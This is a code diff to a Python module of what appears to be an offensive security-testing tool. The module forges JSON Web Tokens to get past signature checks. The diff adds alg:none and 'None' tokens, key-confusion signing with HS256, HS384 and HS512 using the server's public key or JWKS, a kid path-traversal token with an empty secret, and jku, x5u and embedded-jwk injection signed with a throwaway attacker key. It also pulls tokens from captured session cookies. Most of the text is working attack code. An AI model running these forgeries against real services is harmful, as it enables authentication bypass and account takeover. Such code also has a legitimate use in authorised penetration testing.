@@ -23,6 +23,7 @@ if TYPE_CHECKING:  # pragma: no cover
     from hackbot.core.store import HuntStore
 
 _KID_INJECTION = "../../../../dev/null"
+_MAX_JWKS_PARSE_BYTES = 2 * 1024 * 1024
 _JWT_TOKEN_RE = re.compile(r"\beyJ[A-Za-z0-9_-]{4,}\.eyJ[A-Za-z0-9_-]{4,}\.[A-Za-z0-9_-]*")
 _PEM_PUBKEY_RE = re.compile(
     r"-----BEGIN (?:RSA )?PUBLIC KEY-----[\s\S]{32,4096}?-----END (?:RSA )?PUBLIC KEY-----\r?\n?"
@@ -42,8 +43,65 @@ def _encode_segment(obj: Any) -> str:
     return _b64u_encode(json.dumps(obj, separators=(",", ":"), ensure_ascii=True).encode("utf-8"))
 
 
+def _sign_hmac(signing_input: str, secret: bytes, hash_mod: Any) -> str:
+    return _b64u_encode(hmac.new(secret, signing_input.encode("ascii"), hash_mod).digest())
+
+
 def _sign_hs256(signing_input: str, secret: bytes) -> str:
-    return _b64u_encode(hmac.new(secret, signing_input.encode("ascii"), hashlib.sha256).digest())
+    return _sign_hmac(signing_input, secret, hashlib.sha256)
+
+
+def _int_to_b64u(val: int) -> str:
+    byte_len = max(1, (val.bit_length() + 7) // 8)
+    return _b64u_encode(val.to_bytes(byte_len, "big"))
+
+
+def _generate_ephemeral_rsa_signer(kid: str = "hb-ephemeral-1") -> tuple[Any, dict[str, Any]]:
+    """Generate an ephemeral RSA-2048 private key and its matching public JWK dict."""
+    from cryptography.hazmat.primitives.asymmetric import rsa
+
+    priv = rsa.generate_private_key(public_exponent=65537, key_size=2048)
+    pub_nums = priv.public_key().public_numbers()
+    pub_jwk: dict[str, Any] = {
+        "kty": "RSA",
+        "use": "sig",
+        "alg": "RS256",
+        "kid": kid,
+        "n": _int_to_b64u(pub_nums.n),
+        "e": _int_to_b64u(pub_nums.e),
+    }
+    return priv, pub_jwk
+
+
+def _sign_rs256(priv_key: Any, header: dict[str, Any], claims: dict[str, Any]) -> str:
+    from cryptography.hazmat.primitives import hashes
+    from cryptography.hazmat.primitives.asymmetric import padding
+
+    signing_input = f"{_encode_segment(header)}.{_encode_segment(claims)}"
+    sig = priv_key.sign(signing_input.encode("ascii"), padding.PKCS1v15(), hashes.SHA256())
+    return f"{signing_input}.{_b64u_encode(sig)}"
+
+
+def _is_valid_jwt(cand: str) -> bool:
+    s = (cand or "").strip()
+    if s.count(".") != 2:
+        return False
+    try:
+        _split(s)
+        return True
+    except (ValueError, binascii.Error, json.JSONDecodeError):
+        return False
+
+
+def _row_get(row: Any, key: str) -> Any:
+    if row is None:
+        return None
+    if isinstance(row, dict):
+        return row.get(key)
+    try:
+        return row[key] if key in row.keys() else None
+    except Exception:
+        return None
 
 
 def _split(token: str) -> tuple[dict[str, Any], dict[str, Any], str]:
@@ -105,14 +163,14 @@ def _attack_surface(flags: list[str]) -> list[str]:
 
 
 def extract_jwt_from_session(sess: Any) -> str | None:
-    """Extract a raw JWT string from a SQLite `sessions` row (`jwt_raw` or `Authorization: Bearer eyJ...`)."""
+    """Extract a raw JWT string from a SQLite `sessions` row (`jwt_raw`, `headers_json`, or `cookies_json`)."""
     if sess is None:
         return None
-    raw = str(sess["jwt_raw"] or "").strip() if "jwt_raw" in sess.keys() else ""
-    if raw and raw.count(".") >= 2:
+    raw = str(_row_get(sess, "jwt_raw") or "").strip()
+    if raw and _is_valid_jwt(raw):
         return raw
     try:
-        hdrs = json.loads(str(sess["headers_json"] or "{}"))
+        hdrs = json.loads(str(_row_get(sess, "headers_json") or "{}"))
     except ValueError:
         hdrs = {}
     if isinstance(hdrs, dict):
@@ -121,8 +179,19 @@ def extract_jwt_from_session(sess: Any) -> str | None:
                 val = str(v or "").strip()
                 if val.lower().startswith("bearer "):
                     cand = val[7:].strip()
-                    if cand.count(".") >= 2:
+                    if _is_valid_jwt(cand):
                         return cand
+    try:
+        cookies = json.loads(str(_row_get(sess, "cookies_json") or "{}"))
+    except ValueError:
+        cookies = {}
+    if isinstance(cookies, dict):
+        for _ck, cv in cookies.items():
+            val = str(cv or "").strip().strip('"').strip("'")
+            if val.lower().startswith("bearer "):
+                val = val[7:].strip()
+            if _is_valid_jwt(val):
+                return val
     return None
 
 
@@ -169,27 +238,66 @@ def jwt_tamper(
     if _want("alg_none"):
         hdr = {**header, "alg": "none"}
         variants["alg_none"] = {"token": f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}.", "note": "alg:none, empty signature"}
+        hdr_upper = {**header, "alg": "None"}
+        variants["alg_None"] = {
+            "token": f"{_encode_segment(hdr_upper)}.{_encode_segment(tampered_claims)}.",
+            "note": "alg:None (case-sensitive bypass), empty signature",
+        }
 
     if _want("hs256"):
         if pubkey_file:
             try:
-                secret = Path(pubkey_file).read_bytes()
-                hdr = {**header, "alg": "HS256"}
-                signing_input = f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}"
-                variants["hs256"] = {
-                    "token": f"{signing_input}.{_sign_hs256(signing_input, secret)}",
-                    "note": "RS256->HS256 confusion: HMAC-SHA256 signed with the server's RSA public key (raw PEM bytes)",
-                }
-                stripped = secret.rstrip(b"\r\n")
-                if stripped and stripped != secret:
-                    variants["hs256_stripped"] = {
-                        "token": f"{signing_input}.{_sign_hs256(signing_input, stripped)}",
-                        "note": "RS256->HS256 confusion: HMAC-SHA256 signed with trailing-newline-stripped PEM bytes (matches servers using .strip())",
+                raw_bytes = Path(pubkey_file).read_bytes()
+                secret = raw_bytes
+                raw_text = raw_bytes.decode("utf-8", errors="replace")
+                if raw_text.lstrip().startswith("{") and '"keys"' in raw_text:
+                    extracted = _extract_public_keys_from_text(raw_text, str(pubkey_file))
+                    orig_kid = str(header.get("kid") or "").strip()
+                    chosen_pem = b""
+                    if orig_kid:
+                        for src_lbl, pem_b, _kobj in extracted:
+                            if pem_b and src_lbl.endswith(f"#kid={orig_kid}"):
+                                chosen_pem = pem_b
+                                break
+                    if not chosen_pem:
+                        for _src_lbl, pem_b, _kobj in extracted:
+                            if pem_b:
+                                chosen_pem = pem_b
+                                break
+                    if chosen_pem:
+                        secret = chosen_pem
+                    else:
+                        warnings.append("hs256 variant skipped: JWKS pubkey_file contained no convertible RSA/EC public keys")
+                        secret = b""
+                if secret:
+                    hdr256 = {**header, "alg": "HS256"}
+                    si256 = f"{_encode_segment(hdr256)}.{_encode_segment(tampered_claims)}"
+                    variants["hs256"] = {
+                        "token": f"{si256}.{_sign_hmac(si256, secret, hashlib.sha256)}",
+                        "note": "RS256->HS256 confusion: HMAC-SHA256 signed with the server's public key PEM bytes",
+                    }
+                    stripped = secret.rstrip(b"\r\n")
+                    if stripped and stripped != secret:
+                        variants["hs256_stripped"] = {
+                            "token": f"{si256}.{_sign_hmac(si256, stripped, hashlib.sha256)}",
+                            "note": "RS256->HS256 confusion: HMAC-SHA256 signed with trailing-newline-stripped PEM bytes (matches servers using .strip())",
+                        }
+                    hdr384 = {**header, "alg": "HS384"}
+                    si384 = f"{_encode_segment(hdr384)}.{_encode_segment(tampered_claims)}"
+                    variants["hs384"] = {
+                        "token": f"{si384}.{_sign_hmac(si384, secret, hashlib.sha384)}",
+                        "note": "Asymmetric->HS384 confusion: HMAC-SHA384 signed with the server's public key PEM bytes",
+                    }
+                    hdr512 = {**header, "alg": "HS512"}
+                    si512 = f"{_encode_segment(hdr512)}.{_encode_segment(tampered_claims)}"
+                    variants["hs512"] = {
+                        "token": f"{si512}.{_sign_hmac(si512, secret, hashlib.sha512)}",
+                        "note": "Asymmetric->HS512 confusion: HMAC-SHA512 signed with the server's public key PEM bytes",
                     }
             except OSError as exc:
                 warnings.append(f"hs256 variant skipped: cannot read pubkey_file: {exc}")
         else:
-            warnings.append("hs256 variant needs --pubkey-file <server RSA public key PEM>")
+            warnings.append("hs256 variant needs --pubkey-file <server RSA public key PEM or JWKS JSON>")
 
     if _want("kid"):
         hdr = {**header, "kid": _KID_INJECTION, "alg": "HS256"}
@@ -199,17 +307,60 @@ def jwt_tamper(
             "note": f"kid set to {_KID_INJECTION!r} (path traversal to an empty-key file); HS256 signed with empty secret",
         }
 
+    ephemeral_rsa: tuple[Any, dict[str, Any]] | None = None
+
+    def _get_ephemeral_rsa() -> tuple[Any, dict[str, Any]] | None:
+        nonlocal ephemeral_rsa
+        if ephemeral_rsa is None:
+            try:
+                kid_val = str(header.get("kid") or "hb-ephemeral-1")
+                ephemeral_rsa = _generate_ephemeral_rsa_signer(kid=kid_val)
+            except Exception as exc:
+                warnings.append(f"ephemeral RSA key generation failed: {exc}")
+                return None
+        return ephemeral_rsa
+
     if _want("jku"):
         resolved_jku = (jku_url or "").strip()
         if resolved_jku:
-            hdr = {**header, "jku": resolved_jku}
-            variants["jku"] = {
-                "token": f"{_encode_segment(hdr)}.{_encode_segment(tampered_claims)}.",
-                "jku_url": resolved_jku,
-                "note": f"jku points at {resolved_jku} (poll hb oob after replay to prove SSRF/JWKS fetch)",
-            }
+            rsa_pair = _get_ephemeral_rsa()
+            if rsa_pair is not None:
+                priv_key, pub_jwk = rsa_pair
+                hdr = {**header, "alg": "RS256", "kid": pub_jwk["kid"], "jku": resolved_jku}
+                variants["jku"] = {
+                    "token": _sign_rs256(priv_key, hdr, tampered_claims),
+                    "jku_url": resolved_jku,
+                    "jwks": {"keys": [pub_jwk]},
+                    "note": f"RS256-signed with ephemeral key; jku points at {resolved_jku} (host returned jwks or poll hb oob)",
+                }
         else:
             warnings.append("jku variant skipped: requires a registered OOB canary URL (run `hb oob new` first, or pass --jku-url)")
+
+    if _want("x5u"):
+        resolved_x5u = (jku_url or "").strip()
+        if resolved_x5u:
+            rsa_pair = _get_ephemeral_rsa()
+            if rsa_pair is not None:
+                priv_key, pub_jwk = rsa_pair
+                hdr = {**header, "alg": "RS256", "kid": pub_jwk["kid"], "x5u": resolved_x5u}
+                variants["x5u"] = {
+                    "token": _sign_rs256(priv_key, hdr, tampered_claims),
+                    "x5u_url": resolved_x5u,
+                    "note": f"RS256-signed with ephemeral key; x5u points at {resolved_x5u} (poll hb oob after replay to prove SSRF/cert fetch)",
+                }
+        elif mode == "x5u":
+            warnings.append("x5u variant skipped: requires a registered OOB canary URL (run `hb oob new` first, or pass --jku-url)")
+
+    if _want("jwk"):
+        rsa_pair = _get_ephemeral_rsa()
+        if rsa_pair is not None:
+            priv_key, pub_jwk = rsa_pair
+            hdr = {**header, "alg": "RS256", "kid": pub_jwk["kid"], "jwk": pub_jwk}
+            variants["jwk"] = {
+                "token": _sign_rs256(priv_key, hdr, tampered_claims),
+                "jwk": pub_jwk,
+                "note": "Embedded attacker JWK header injection: RS256-signed with matching ephemeral RSA private key",
+            }
 
     if _want("claim"):
         if claims:
@@ -266,17 +417,18 @@ def _extract_public_keys_from_text(text: str, source: str) -> list[tuple[str, by
     """Extract `(source, pem_bytes, crypto_key_or_none)` candidates from PEM or JWKS text."""
     found: list[tuple[str, bytes, Any]] = []
     seen_pems: set[bytes] = set()
-    sample = (text or "")[:65_536]
+    full_text = text or ""
 
-    for m in _PEM_PUBKEY_RE.finditer(sample):
-        pem_b = m.group(0).encode("utf-8", errors="ignore")
-        if pem_b not in seen_pems:
-            seen_pems.add(pem_b)
-            found.append((source, pem_b, None))
-
-    if '"keys"' in sample and ('"kty"' in sample or '"n"' in sample):
+    # Parse full JWKS JSON up to 2 MiB BEFORE slicing regex scans to 65,536 chars.
+    stripped = full_text.strip()
+    if (
+        len(stripped) <= _MAX_JWKS_PARSE_BYTES
+        and stripped.startswith("{")
+        and '"keys"' in stripped
+        and ('"kty"' in stripped or '"n"' in stripped)
+    ):
         try:
-            doc = json.loads(sample)
+            doc = json.loads(stripped)
         except ValueError:
             doc = None
         if isinstance(doc, dict) and isinstance(doc.get("keys"), list):
@@ -287,7 +439,7 @@ def _extract_public_keys_from_text(text: str, source: str) -> list[tuple[str, by
                 pyjwt = None
                 serialization = None
             if pyjwt is not None:
-                for jwk in doc["keys"][:8]:
+                for jwk in doc["keys"][:64]:
                     if not isinstance(jwk, dict) or not jwk.get("kty"):
                         continue
                     try:
@@ -307,9 +459,19 @@ def _extract_public_keys_from_text(text: str, source: str) -> list[tuple[str, by
                                 )
                             kid = str(jwk.get("kid") or "")
                             src_lbl = f"{source}#kid={kid}" if kid else source
+                            if pem_b:
+                                seen_pems.add(pem_b)
                             found.append((src_lbl, pem_b, key_obj))
                     except Exception:
                         continue
+
+    sample = full_text[:65_536]
+    for m in _PEM_PUBKEY_RE.finditer(sample):
+        pem_b = m.group(0).encode("utf-8", errors="ignore")
+        if pem_b not in seen_pems:
+            seen_pems.add(pem_b)
+            found.append((source, pem_b, None))
+
     return found
 
 
@@ -428,7 +590,7 @@ def resolve_target_pubkeys(
         """
         SELECT flow_id, path_shape, body_len, flow_file_ref
         FROM observations
-        WHERE target_id = ? AND status BETWEEN 200 AND 299 AND COALESCE(body_len, 0) BETWEEN 64 AND 32768
+        WHERE target_id = ? AND status BETWEEN 200 AND 299 AND COALESCE(body_len, 0) BETWEEN 64 AND 2097152
         ORDER BY ts DESC
         LIMIT 120
         """,
@@ -618,6 +780,14 @@ def _header_ci(headers: Any, name: str) -> str:
     return ""
 
 
+def _flow_body(flow: dict[str, Any], which: str) -> Any:
+    """Lossless body for `request`/`response`: `<which>_body_b64` (binary/non-UTF-8 bytes) wins over the text field."""
+    b64_val = flow.get(f"{which}_body_b64")
+    if isinstance(b64_val, str) and b64_val:
+        return base64.b64decode(b64_val, validate=True)
+    return flow.get(f"{which}_body")
+
+
 def _decode_grpc_web_text(text: str) -> bytes:
     cleaned = re.sub(r"\s+", "", text or "")
     if not cleaned:
@@ -725,8 +895,11 @@ def _coerce_proto_bytes(
             return None, False, f"flow file for {raw!r} is missing on disk"
         with gzip.open(fpath, "rt", encoding="utf-8") as gz:
             flow = json.loads(gz.read())
-        req_body = flow.get("request_body")
-        resp_body = flow.get("response_body")
+        try:
+            req_body = _flow_body(flow, "request")
+            resp_body = _flow_body(flow, "response")
+        except (binascii.Error, ValueError) as exc:
+            return None, False, f"cannot decode base64 body in flow {raw!r}: {exc}"
         legacy_body = flow.get("body")
         req_ct = _header_ci(flow.get("request_headers"), "content-type")
         resp_ct = _header_ci(flow.get("response_headers"), "content-type") or str(flow.get("content_type") or "")
